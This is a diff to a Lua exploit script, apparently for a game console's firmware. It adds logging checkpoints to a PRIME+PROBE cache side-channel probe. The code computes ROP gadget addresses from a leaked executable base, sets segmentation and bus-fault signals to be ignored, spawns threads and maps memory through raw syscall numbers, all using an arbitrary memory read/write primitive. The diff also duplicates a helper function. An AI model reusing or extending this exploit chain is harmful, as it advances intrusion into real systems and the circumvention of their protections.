@@ -34,8 +34,17 @@
 -- Escalation path if the pattern is content-stable: same test with
 -- sys 663 wait on a held slot vs released slot (state visible at cache level).
 
-print("=== PROBE p897: PRIME+PROBE per-set fingerprint ===")
+print("=== PROBE p897 v2: PRIME+PROBE per-set fingerprint (14.23 live catalog) ===")
 print("")
+-- p897 v2 changes from p897 (VOID, loader-killed 2026-12-04 091613):
+--   - phase-gated: sigaction(11/12,SIG_IGN) FIRST, then lenient pcall per phase
+--   - only ONE thr_new(455) spawn at a time (measurement first, then counter), with
+--     keepalive gate between phases
+--   - the syscall under test runs through fcall_with_rax on the MAIN thread
+--     (not in a ROP chain), because the counter thread is what supplies timing;
+--     the syscall fires AFTER the counter thread has been launched, in this
+--     main thread, between the prime (nothing touched) and probe phase
+--   - the mmap law is matched to 1199m exactly (get_hi_lo shape) at every stage
 
 local function N(v)
     if v == nil then return nil end
@@ -67,6 +76,11 @@ local function rq(a)
     local ok, v = pcall(function() return memory.read_qword(uint64(a)) end)
     if ok then return v end return nil
 end
+local function get_hi_lo(val)
+    if type(val) == "table" and val.h then return val.h, val.l end
+    return 0, N(val)
+end
+
 
 local function get_hi_lo(val)
     if type(val) == "table" and val.h then return val.h, val.l end
@@ -89,6 +103,7 @@ if ehi < 0 then ehi = ehi + 0x100000000 end
 print(string.format("dynlib base lo=0x%08X hi=0x%08X", elo, ehi))
 local eb = uint64(string.format("0x%X%08X", ehi, elo))
 print("eboot=" .. string.format("0x%08X%08X", ehi, elo))
+print("  (checkpoint A: pre-gadget-caches-eprint)")
 
 local g_pop_rax    = eb + 0x992
 local g_pop_rdi    = eb + 0xC9DFE
@@ -98,12 +113,15 @@ local g_mov_m_rax  = eb + 0x92C67
 local g_mov_rax_mem= eb + 0x1EEBB
 local g_lfence_ret = nil    -- 1199e found none
 local g_xor_rax    = eb + 0x7478A
+print("  (checkpoint B: gadget catalog built)")
 
 -- sigaction 11/12 to SIG_IGN (the 14.10/22/23 discipline)
 local sa = memory.alloc(0x20)
 wq(N(sa), uint64(1)); wd(N(sa) + 8, 0); wq(N(sa) + 16, uint64(0))
 pcall(function() mk(416)(uint64(11), sa, uint64(0)) end)
+print("  (checkpoint C: sigaction 11 done)")
 pcall(function() mk(416)(uint64(12), sa, uint64(0)) end)
+print("  (checkpoint D: sigaction 12 done)")
 
 local tcb = memory.alloc(0x1000)
 local tcb_a = N(tcb)
@@ -123,8 +141,10 @@ local sc_mmap = mk(477)
 local probe_block = sc_mmap(uint64(0), uint64(0x4000), uint64(3),
     uint64(0x1002), uint64(0xFFFFFFFF), uint64(0))
 local pbh, pbl = get_hi_lo(probe_block)
+print("  (checkpoint E: probe_block mmap done, hi=" .. tostring(pbh) .. ")")
 if pbh >= 0xFFFF0000 then print("FATAL probe_block mmap"); return end
 local pb = pbl
+print("  (checkpoint F: pb=" .. tostring(pb) .. ")")
 for i = 0, 0x3FF8, 8 do wq(pb + i, uint64(0)) end
 local pb_lines = {}
 for s = 0, 7 do pb_lines[s] = pb + s * 512 end
